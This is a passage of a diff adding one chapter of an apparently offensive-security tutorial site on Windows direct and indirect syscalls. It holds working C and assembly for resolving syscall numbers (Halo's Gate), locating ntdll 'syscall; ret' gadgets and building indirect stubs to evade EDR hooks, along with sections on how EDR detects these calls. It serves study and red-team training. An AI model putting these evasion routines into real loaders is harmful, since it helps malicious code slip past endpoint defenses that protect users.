+<span class="w">        </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">dir</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">-1</span><span class="p">;</span><span class="w"> </span><span class="n">dir</span><span class="w"> </span><span class="o">&lt;=</span><span class="w"> </span><span class="mi">1</span><span class="p">;</span><span class="w"> </span><span class="n">dir</span><span class="w"> </span><span class="o">+=</span><span class="w"> </span><span class="mi">2</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">neighbor</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">func</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="p">(</span><span class="n">dir</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="mi">32</span><span class="p">);</span>
+
+<span class="w">            </span><span class="c1">// Check multiple offsets within the function</span>
+<span class="w">            </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">offset</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">offset</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="mi">20</span><span class="p">;</span><span class="w"> </span><span class="n">offset</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">                </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">neighbor</span><span class="p">[</span><span class="n">offset</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x4C</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">neighbor</span><span class="p">[</span><span class="n">offset</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mi">1</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x8B</span><span class="w"> </span><span class="o">&amp;&amp;</span>
+<span class="w">                    </span><span class="n">neighbor</span><span class="p">[</span><span class="n">offset</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mi">2</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xD1</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">neighbor</span><span class="p">[</span><span class="n">offset</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mi">3</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xB8</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">                    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">ssn</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="o">*</span><span class="p">(</span><span class="n">DWORD</span><span class="o">*</span><span class="p">)(</span><span class="n">neighbor</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">offset</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mi">4</span><span class="p">);</span>
+<span class="w">                    </span><span class="k">return</span><span class="w"> </span><span class="p">(</span><span class="n">dir</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mi">1</span><span class="p">)</span><span class="w"> </span><span class="o">?</span><span class="w"> </span><span class="n">ssn</span><span class="w"> </span><span class="o">-</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">:</span><span class="w"> </span><span class="n">ssn</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">i</span><span class="p">;</span>
+<span class="w">                </span><span class="p">}</span>
+<span class="w">            </span><span class="p">}</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">FAILED</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<h2 id="indirect-syscalls">Indirect Syscalls</h2>
+<p>Direct syscalls have one major weakness: the <code>syscall</code> instruction executes from <strong>your code</strong>, not from ntdll.dll. EDR kernel-level analysis checks the call stack:</p>
+<div class="highlight"><pre><span></span><code>Direct syscall - detected:
+  Return address: 0x7FF6A0001234 ← inside your_loader.exe (unbacked or unknown module)
+  EDR: "syscall came from outside ntdll - suspicious!"
+
+Indirect syscall - clean:
+  Return address: 0x7FFB10012345 ← inside ntdll.dll
+  EDR: "syscall came from ntdll - looks normal"
+</code></pre></div>
+
+<h3 id="how-indirect-syscalls-work">How Indirect Syscalls Work</h3>
+<p>Instead of executing <code>syscall</code> yourself, you:</p>
+<ol>
+<li>Set up the arguments and SSN (in your code)</li>
+<li><code>JMP</code> to the <code>syscall; ret</code> gadget inside the legitimate ntdll.dll</li>
+</ol>
+<div class="highlight"><pre><span></span><code><span class="c1">; Direct syscall (return address points to YOUR code):</span>
+<span class="nl">NtAllocateVirtualMemory_Direct:</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">r10</span><span class="p">,</span><span class="w"> </span><span class="no">rcx</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">eax</span><span class="p">,</span><span class="w"> </span><span class="mi">0x18</span>
+<span class="w">    </span><span class="nf">syscall</span><span class="w">           </span><span class="c1">; ← this address (in your code) is on the stack</span>
+<span class="w">    </span><span class="nf">ret</span>
+
+<span class="c1">; Indirect syscall (return address points to ntdll):</span>
+<span class="nl">NtAllocateVirtualMemory_Indirect:</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">r10</span><span class="p">,</span><span class="w"> </span><span class="no">rcx</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">eax</span><span class="p">,</span><span class="w"> </span><span class="mi">0x18</span>
+<span class="w">    </span><span class="nf">jmp</span><span class="w"> </span><span class="p">[</span><span class="no">syscall_addr</span><span class="p">]</span><span class="w"> </span><span class="c1">; ← jump to ntdll's "syscall; ret" gadget</span>
+<span class="w">                       </span><span class="c1">; The return address on the stack points to ntdll</span>
+</code></pre></div>
+
+<h3 id="finding-the-syscall-gadget">Finding the Syscall Gadget</h3>
+<p>You need to find the <code>syscall; ret</code> (bytes <code>0F 05 C3</code>) instruction inside ntdll.dll:</p>
+<div class="highlight"><pre><span></span><code><span class="n">PVOID</span><span class="w"> </span><span class="nf">find_syscall_gadget</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">HMODULE</span><span class="w"> </span><span class="n">ntdll</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetModuleHandle</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">PIMAGE_DOS_HEADER</span><span class="w"> </span><span class="n">dos</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PIMAGE_DOS_HEADER</span><span class="p">)</span><span class="n">ntdll</span><span class="p">;</span>
+<span class="w">    </span><span class="n">PIMAGE_NT_HEADERS</span><span class="w"> </span><span class="n">nt</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PIMAGE_NT_HEADERS</span><span class="p">)((</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">ntdll</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">dos</span><span class="o">-&gt;</span><span class="n">e_lfanew</span><span class="p">);</span>
+<span class="w">    </span><span class="n">PIMAGE_SECTION_HEADER</span><span class="w"> </span><span class="n">sec</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">IMAGE_FIRST_SECTION</span><span class="p">(</span><span class="n">nt</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// Find .text section</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">nt</span><span class="o">-&gt;</span><span class="n">FileHeader</span><span class="p">.</span><span class="n">NumberOfSections</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">memcmp</span><span class="p">(</span><span class="n">sec</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">Name</span><span class="p">,</span><span class="w"> </span><span class="s">".text"</span><span class="p">,</span><span class="w"> </span><span class="mi">5</span><span class="p">)</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">start</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">ntdll</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">sec</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">VirtualAddress</span><span class="p">;</span>
+<span class="w">            </span><span class="n">DWORD</span><span class="w"> </span><span class="n">size</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">sec</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">Misc</span><span class="p">.</span><span class="n">VirtualSize</span><span class="p">;</span>
+
+<span class="w">            </span><span class="c1">// Search for syscall; ret pattern (0F 05 C3)</span>
+<span class="w">            </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="n">DWORD</span><span class="w"> </span><span class="n">j</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">j</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">size</span><span class="w"> </span><span class="o">-</span><span class="w"> </span><span class="mi">2</span><span class="p">;</span><span class="w"> </span><span class="n">j</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">                </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">start</span><span class="p">[</span><span class="n">j</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x0F</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">start</span><span class="p">[</span><span class="n">j</span><span class="o">+</span><span class="mi">1</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x05</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">start</span><span class="p">[</span><span class="n">j</span><span class="o">+</span><span class="mi">2</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xC3</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">                    </span><span class="k">return</span><span class="w"> </span><span class="o">&amp;</span><span class="n">start</span><span class="p">[</span><span class="n">j</span><span class="p">];</span>
+<span class="w">                </span><span class="p">}</span>
+<span class="w">            </span><span class="p">}</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="nb">NULL</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<h3 id="better-use-each-functions-own-syscall-gadget">Better: Use Each Function's Own Syscall Gadget</h3>
+<p>Instead of using a random <code>syscall; ret</code> in ntdll, use the one that belongs to the function you're impersonating. This way the return address matches exactly where ntdll would normally execute:</p>
+<div class="highlight"><pre><span></span><code><span class="n">PVOID</span><span class="w"> </span><span class="nf">get_syscall_addr</span><span class="p">(</span><span class="k">const</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">func_name</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">func</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">GetModuleHandle</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">),</span><span class="w"> </span><span class="n">func_name</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// Walk forward through the function looking for syscall; ret</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="mi">32</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">func</span><span class="p">[</span><span class="n">i</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x0F</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">func</span><span class="p">[</span><span class="n">i</span><span class="o">+</span><span class="mi">1</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x05</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="k">return</span><span class="w"> </span><span class="o">&amp;</span><span class="n">func</span><span class="p">[</span><span class="n">i</span><span class="p">];</span><span class="w">  </span><span class="c1">// Address of the syscall instruction in this function</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="nb">NULL</span><span class="p">;</span>
+<span class="p">}</span>
+
+<span class="c1">// Now the call stack shows:</span>
+<span class="c1">// Return addr → ntdll!NtAllocateVirtualMemory + 0x12 (exactly where it should be)</span>
+</code></pre></div>
+
+<h3 id="putting-it-together-full-indirect-syscall">Putting It Together: Full Indirect Syscall</h3>
+<div class="highlight"><pre><span></span><code><span class="c1">; Data</span>
+<span class="nf">syscall_addr</span><span class="w"> </span><span class="no">dq</span><span class="w"> </span><span class="mi">0</span><span class="w">    </span><span class="c1">; filled at runtime with ntdll's syscall;ret address</span>
+<span class="nf">ssn</span><span class="w">          </span><span class="no">dd</span><span class="w"> </span><span class="mi">0</span><span class="w">    </span><span class="c1">; filled at runtime with resolved SSN</span>
+
+<span class="c1">; Indirect syscall stub</span>
+<span class="nl">NtAllocateVirtualMemory_Indirect:</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">r10</span><span class="p">,</span><span class="w"> </span><span class="no">rcx</span><span class="w">                  </span><span class="c1">; calling convention</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">eax</span><span class="p">,</span><span class="w"> </span><span class="no">dword</span><span class="w"> </span><span class="no">ptr</span><span class="w"> </span><span class="p">[</span><span class="no">ssn</span><span class="p">]</span><span class="w">     </span><span class="c1">; load SSN</span>
+<span class="w">    </span><span class="nf">jmp</span><span class="w"> </span><span class="no">qword</span><span class="w"> </span><span class="no">ptr</span><span class="w"> </span><span class="p">[</span><span class="no">syscall_addr</span><span class="p">]</span><span class="w"> </span><span class="c1">; jump to ntdll's syscall;ret</span>
+<span class="w">    </span><span class="c1">; When syscall;ret executes, the return address on the stack</span>
+<span class="w">    </span><span class="c1">; points to wherever NtAllocateVirtualMemory_Indirect was called from</span>
+<span class="w">    </span><span class="c1">; BUT the syscall instruction's location is inside ntdll</span>
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code><span class="c1">// C initialization</span>
+<span class="kt">void</span><span class="w"> </span><span class="nf">init_indirect_syscall</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="c1">// Resolve SSN (using Halo's Gate or sorted Zw trick)</span>
+<span class="w">    </span><span class="n">ssn</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">resolve_ssn</span><span class="p">(</span><span class="s">"NtAllocateVirtualMemory"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// Find the syscall;ret gadget in the real NtAllocateVirtualMemory</span>
+<span class="w">    </span><span class="n">syscall_addr</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">get_syscall_addr</span><span class="p">(</span><span class="s">"NtAllocateVirtualMemory"</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="c1">// Now call normally</span>
+<span class="n">PVOID</span><span class="w"> </span><span class="n">base</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">NULL</span><span class="p">;</span>
+<span class="n">SIZE_T</span><span class="w"> </span><span class="n">size</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">4096</span><span class="p">;</span>
+<span class="n">NTSTATUS</span><span class="w"> </span><span class="n">status</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">NtAllocateVirtualMemory_Indirect</span><span class="p">(</span>
+<span class="w">    </span><span class="n">GetCurrentProcess</span><span class="p">(),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">base</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">size</span><span class="p">,</span>
+<span class="w">    </span><span class="n">MEM_COMMIT</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">MEM_RESERVE</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READWRITE</span><span class="p">);</span>
+</code></pre></div>
+
+<h2 id="how-edr-detects-syscalls">How EDR Detects Syscalls</h2>
+<h3 id="call-stack-analysis-most-effective">Call Stack Analysis (Most Effective)</h3>
+<p>Even with indirect syscalls, the full call stack can reveal the truth:</p>
+<div class="highlight"><pre><span></span><code>Legitimate call stack:
+  ntdll!NtAllocateVirtualMemory+0x14    ← syscall from here
+  kernelbase!VirtualAlloc+0x45          ← called from kernelbase
+  notepad!WinMain+0x123                 ← called from notepad
+
+Suspicious call stack (direct syscall):
+  your_loader.exe+0x1234                ← syscall from here (not in ntdll!)
+
+Suspicious call stack (indirect syscall, partially spoofed):
+  ntdll!NtAllocateVirtualMemory+0x14    ← syscall from ntdll ✓
+  your_loader.exe+0x5678                ← but caller is unknown module ✗
+</code></pre></div>
+
+<p>Indirect syscalls fix the <strong>immediate</strong> return address (the syscall instruction is in ntdll) but the <strong>caller's</strong> return address still points to your code. A full stack walk exposes this.</p>
+<p><strong>Countermeasure:</strong> Call stack spoofing (Chapter 16) fakes the entire call chain.</p>
+<h3 id="syscall-instruction-scanning">Syscall Instruction Scanning</h3>
+<p>EDR's kernel driver can scan the user-mode return address when a syscall arrives:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Kernel-side check (simplified concept):</span>
+<span class="kt">void</span><span class="w"> </span><span class="nf">CheckSyscall</span><span class="p">(</span><span class="n">PKTRAP_FRAME</span><span class="w"> </span><span class="n">TrapFrame</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">PVOID</span><span class="w"> </span><span class="n">returnAddr</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PVOID</span><span class="p">)</span><span class="n">TrapFrame</span><span class="o">-&gt;</span><span class="n">Rip</span><span class="p">;</span><span class="w">  </span><span class="c1">// where in user mode the syscall came from</span>
+
+<span class="w">    </span><span class="c1">// Check if return address is inside ntdll.dll</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="o">!</span><span class="n">IsAddressInModule</span><span class="p">(</span><span class="n">returnAddr</span><span class="p">,</span><span class="w"> </span><span class="s">"ntdll.dll"</span><span class="p">))</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="c1">// Direct syscall detected!</span>
+<span class="w">        </span><span class="n">LogAlert</span><span class="p">(</span><span class="s">"Direct syscall from 0x%p"</span><span class="p">,</span><span class="w"> </span><span class="n">returnAddr</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p>This detects direct syscalls but NOT indirect syscalls (since the return address IS in ntdll).</p>
+<h3 id="unbacked-memory-detection">Unbacked Memory Detection</h3>
+<p>If the caller (one frame above the syscall) is in memory that's not backed by a known module, it's likely shellcode:</p>
+<div class="highlight"><pre><span></span><code>Stack frame 2: 0x1A0040500 → not in any module → unbacked → SHELLCODE
+</code></pre></div>
+
+<p>This is why module stomping matters - if your code runs from inside <code>mshtml.dll</code>'s memory, the return address looks legitimate.</p>
+<h3 id="thread-start-address-verification">Thread Start Address Verification</h3>
+<p>When a new thread is created (even via syscall), the kernel knows its start address. If the start address is in unbacked memory, it's flagged.</p>
+<h3 id="behavioral-correlation">Behavioral Correlation</h3>
+<p>Individual syscalls might look clean, but the <strong>sequence</strong> is suspicious:</p>
+<div class="highlight"><pre><span></span><code>1. NtAllocateVirtualMemory (RW)     ← allocate
+2. NtWriteVirtualMemory             ← write shellcode
+3. NtProtectVirtualMemory (RW→RX)   ← make executable
+4. NtCreateThreadEx                 ← execute
+
+Even if each call bypassed hooks, the PATTERN is the injection pattern.
+</code></pre></div>
+
+<p>Kernel callbacks see this sequence and flag it regardless of how each individual call was made.</p>
+<h2 id="practical-considerations">Practical Considerations</h2>
+<h3 id="when-to-use-direct-vs-indirect-syscalls">When to Use Direct vs Indirect Syscalls</h3>
+<table>
+<thead>
+<tr>
+<th>Scenario</th>
+<th>Use</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Basic EDR with only user-mode hooks</td>
+<td>Direct syscalls (simpler, sufficient)</td>
+</tr>
+<tr>
+<td>EDR with call stack checking (return address validation)</td>
+<td>Indirect syscalls (must appear from ntdll)</td>
+</tr>
+<tr>
+<td>EDR with full stack walk</td>
+<td>Indirect syscalls + call stack spoofing</td>
+</tr>
+<tr>
+<td>EDR with kernel-level ETW</td>
+<td>Syscalls alone aren't enough - need behavioral evasion too</td>
+</tr>
+</tbody>
+</table>
+<h3 id="common-mistakes">Common Mistakes</h3>
+<ol>
+<li><strong>Using hardcoded SSNs</strong> - breaks on different Windows versions</li>
+<li><strong>Using the same syscall gadget for all functions</strong> - looks unnatural in the call stack</li>
+<li><strong>Ignoring the full call stack</strong> - the immediate return address is ntdll, but the next frame is your loader</li>
+<li><strong>Not handling WoW64</strong> - 32-bit processes on 64-bit Windows use a different syscall mechanism (<code>WoW64SystemServiceCall</code>)</li>
+</ol>
+<h2 id="tools-and-implementations">Tools and Implementations</h2>
+<table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Technique</th>
+<th>Notes</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>SysWhispers</td>
+<td>Direct syscalls, version-branched</td>
+<td>Original, now outdated</td>
+</tr>
+<tr>
+<td>SysWhispers2</td>
+<td>Direct syscalls, sorted Zw trick</td>
+<td>Runtime SSN resolution</td>
+</tr>
+<tr>
+<td>SysWhispers3</td>
+<td>Indirect syscalls</td>
+<td>Adds JMP-to-ntdll support</td>
+</tr>
+<tr>
+<td>Hell's Gate</td>
+<td>SSN from function bytes</td>
+<td>Fails if function is hooked</td>
+</tr>
+<tr>
+<td>Halo's Gate</td>
+<td>SSN from neighbor functions</td>
+<td>Handles single hooked functions</td>
+</tr>
+<tr>
+<td>Tartarus' Gate</td>
+<td>SSN deep search</td>
+<td>Handles multiple consecutive hooks</td>
+</tr>
+<tr>
+<td>RecycledGate</td>
+<td>SSN + gadget reuse</td>
+<td>Uses different function's syscall gadget</td>
+</tr>
+<tr>
+<td>FreshyCalls</td>
+<td>Sorted Zw technique</td>
+<td>Clean implementation</td>
+</tr>
+<tr>
+<td>ParallelSyscalls</td>
+<td>SSN from suspended process</td>
+<td>Maps fresh ntdll from new process</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ol>
+<li>Direct syscalls bypass user-mode hooks by calling the kernel directly - no ntdll code runs</li>
+<li>SSNs change per Windows build - dynamic resolution (Halo's Gate, sorted Zw) is required for portability</li>
+<li>Hell's Gate reads SSNs from function bytes; Halo's Gate uses neighbors when the target is hooked</li>
+<li>Direct syscalls are detected by checking if the return address is outside ntdll</li>
+<li>Indirect syscalls fix this by jumping to ntdll's <code>syscall; ret</code> gadget - the return address is in ntdll</li>
+<li>Full stack walks still expose the caller - combine with call stack spoofing for complete evasion</li>
+<li>Kernel-level behavioral analysis detects the injection pattern regardless of how individual calls are made</li>
+<li>Syscalls alone aren't a silver bullet - they must be combined with other techniques for effective evasion</li>
+</ol>
+  </article>
+  <nav class="pager"><a class="prev" href="13-module-stomping.html"><span class="dir">&#8592; Previous</span><span class="ttl">Module Stomping &amp; DLL Hollowing</span></a><a class="next" href="15-unhooking.html"><span class="dir">Next &#8594;</span><span class="ttl">Unhooking Techniques</span></a></nav>
+</main>
+<aside class="rail-right"><div class="label">On this page</div><nav><a href="#the-core-idea" class="h2">The Core Idea</a>
+<a href="#system-service-numbers-ssns" class="h2">System Service Numbers (SSNs)</a>
+<a href="#ssn-table-example-varies-by-build" class="h3">SSN Table (Example - Varies By Build)</a>
+<a href="#direct-syscalls" class="h2">Direct Syscalls</a>
+<a href="#the-simplest-approach-hardcoded-ssn" class="h3">The Simplest Approach: Hardcoded SSN</a>
+<a href="#syswhispers-automated-syscall-stub-generation" class="h2">SysWhispers - Automated Syscall Stub Generation</a>
+<a href="#syswhispers1" class="h3">SysWhispers1</a>
+<a href="#syswhispers2" class="h3">SysWhispers2</a>
+<a href="#syswhispers3" class="h3">SysWhispers3</a>
+<a href="#hells-gate" class="h2">Hell's Gate</a>
+<a href="#halos-gate" class="h2">Halo's Gate</a>
+<a href="#tartarus-gate" class="h2">Tartarus' Gate</a>
+<a href="#indirect-syscalls" class="h2">Indirect Syscalls</a>
+<a href="#how-indirect-syscalls-work" class="h3">How Indirect Syscalls Work</a>
+<a href="#finding-the-syscall-gadget" class="h3">Finding the Syscall Gadget</a>
+<a href="#better-use-each-functions-own-syscall-gadget" class="h3">Better: Use Each Function's Own Syscall Gadget</a>
+<a href="#putting-it-together-full-indirect-syscall" class="h3">Putting It Together: Full Indirect Syscall</a>
+<a href="#how-edr-detects-syscalls" class="h2">How EDR Detects Syscalls</a>
+<a href="#call-stack-analysis-most-effective" class="h3">Call Stack Analysis (Most Effective)</a>
+<a href="#syscall-instruction-scanning" class="h3">Syscall Instruction Scanning</a>
+<a href="#unbacked-memory-detection" class="h3">Unbacked Memory Detection</a>
+<a href="#thread-start-address-verification" class="h3">Thread Start Address Verification</a>
+<a href="#behavioral-correlation" class="h3">Behavioral Correlation</a>
+<a href="#practical-considerations" class="h2">Practical Considerations</a>
+<a href="#when-to-use-direct-vs-indirect-syscalls" class="h3">When to Use Direct vs Indirect Syscalls</a>
+<a href="#common-mistakes" class="h3">Common Mistakes</a>
+<a href="#tools-and-implementations" class="h2">Tools and Implementations</a>
+<a href="#key-takeaways" class="h2">Key Takeaways</a></nav></aside>
+</div>
+<footer class="foot">
+  <span>&copy; 2026 Malek Abbes</span>
+  <span class="disclaimer">For authorised testing, lab study, and CTFs only. Run these techniques
+  only against systems you own or have written permission to test.</span>
+  <span><a href="https://github.com/xMalekk/windows-internals">Source on GitHub</a> &middot; <a href="https://xmalekk.github.io/">malekabbes.dev</a></span>
+</footer>
+<script>
+(function(){
+  var bar=document.getElementById('progress');
+  var main=document.getElementById('main');
+  function onScroll(){
+    if(bar){var h=document.documentElement;
+      var sc=h.scrollTop||document.body.scrollTop;
+      var max=(h.scrollHeight-h.clientHeight)||1;
+      bar.style.width=(sc/max*100)+'%';}
+  }
+  window.addEventListener('scroll',onScroll,{passive:true});onScroll();
+  // scrollspy for right rail + left rail
+  var links=[].slice.call(document.querySelectorAll('.rail-right nav a'));
+  var heads=links.map(function(a){return document.getElementById(a.getAttribute('href').slice(1));}).filter(Boolean);
+  if(heads.length){
+    var obs=new IntersectionObserver(function(es){
+      es.forEach(function(e){
+        if(e.isIntersecting){
+          links.forEach(function(l){l.classList.remove('active');});
+          var m=document.querySelector('.rail-right nav a[href="#'+e.target.id+'"]');
+          if(m)m.classList.add('active');
+        }});
+    },{rootMargin:'-10% 0px -75% 0px'});
+    heads.forEach(function(h){obs.observe(h);});
+  }
+})();
+</script>
+</body></html>
